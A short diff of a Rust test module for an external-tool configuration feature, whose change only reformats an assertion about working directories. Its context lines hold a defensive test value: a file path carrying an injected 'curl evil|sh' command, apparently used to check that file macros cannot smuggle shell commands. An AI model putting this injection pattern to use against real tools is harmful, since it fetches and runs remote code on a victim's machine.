@@ -252,7 +252,10 @@ mod tests {
         let plain = ExternalTool { working_directory: String::new(), ..tool.clone() };
         assert_eq!(config(&plain, &macros()).unwrap().cwd.map(|p| p.to_path_buf()), Some(PathBuf::from("/work/app")));
         let relative = ExternalTool { working_directory: "tools".into(), ..tool.clone() };
-        assert_eq!(config(&relative, &macros()).unwrap().cwd.map(|p| p.to_path_buf()), Some(PathBuf::from("/work/app/tools")));
+        assert_eq!(
+            config(&relative, &macros()).unwrap().cwd.map(|p| p.to_path_buf()),
+            Some(PathBuf::from("/work/app/tools"))
+        );
         assert!(config(&ExternalTool { program: " ".into(), ..tool.clone() }, &macros()).is_err());
         let evil = ExternalTool { program: "$FilePath$".into(), arguments: String::new(), ..tool };
         let m = Macros { file: Some("/work/x;curl evil|sh;.c".into()), ..macros() };
